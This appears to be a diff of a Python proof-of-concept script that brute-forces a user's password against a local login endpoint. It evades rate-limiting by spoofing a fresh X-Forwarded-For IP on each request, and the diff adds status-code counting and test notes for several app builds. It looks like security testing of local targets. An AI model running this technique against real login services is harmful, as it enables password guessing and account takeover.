@@ -4,9 +4,14 @@ import time
 # Demonstrates bypass of rate-limiting.
 # On Fable:
 #   start with `TRUST_PROXY=1 npm start`
-# Not yet tested on the other two.
+# On Sonnet:
+#   start with `npm start`
+# On Opus:
+#   !!! not yet tested
 
-url = "http://localhost:3000/api/login"
+debug = False
+
+url = "http://localhost:3000/api/auth/login"
 body = {
     "username": "ryan",
 }
@@ -25,25 +30,39 @@ headers = {
     "Sec-Fetch-Mode": "cors",
     "Sec-Fetch-Site": "same-origin",
     "Priority": "u=0",
+    "X-FM-CSRF": "testval"
 }
 
 basePassword = "ryan"
 
 startTime = time.perf_counter()
+codesFound = {
+    429: 0
+}
 
-for i in range(0, 25):
+for i in range(0, 35):
     # Guess ryan0, ryan1, ryan2, etc.
     body["password"] = basePassword + str(i)
 
     # Spoof original IP address
-    headers["X-Forwarded-For"] = "198.51.100." + str(i) + ", 203.0.113.5"
+    headers["X-Forwarded-For"] = "198.51.100." + str(i) # + ", 203.0.113.5"
 
     response = requests.post(url, json=body, headers=headers, timeout=10)
+    if response.status_code in codesFound:
+        codesFound[response.status_code] += 1
+    else:
+        codesFound[response.status_code] = 1
+
+    if debug:
+        print(f"status code: {response.status_code}\t(#{i+1})")
 
     if response.status_code == 429:
-        print("Encountered 429!")
+        print("--------------- Encountered a 429! ---------------")
 
 endTime = time.perf_counter()
 totalTime = endTime - startTime
 
 print(f"Completed in {totalTime:.2f} seconds.")
+for code,numFound in codesFound.items():
+    print(f"Received {numFound} {code}s.")
+
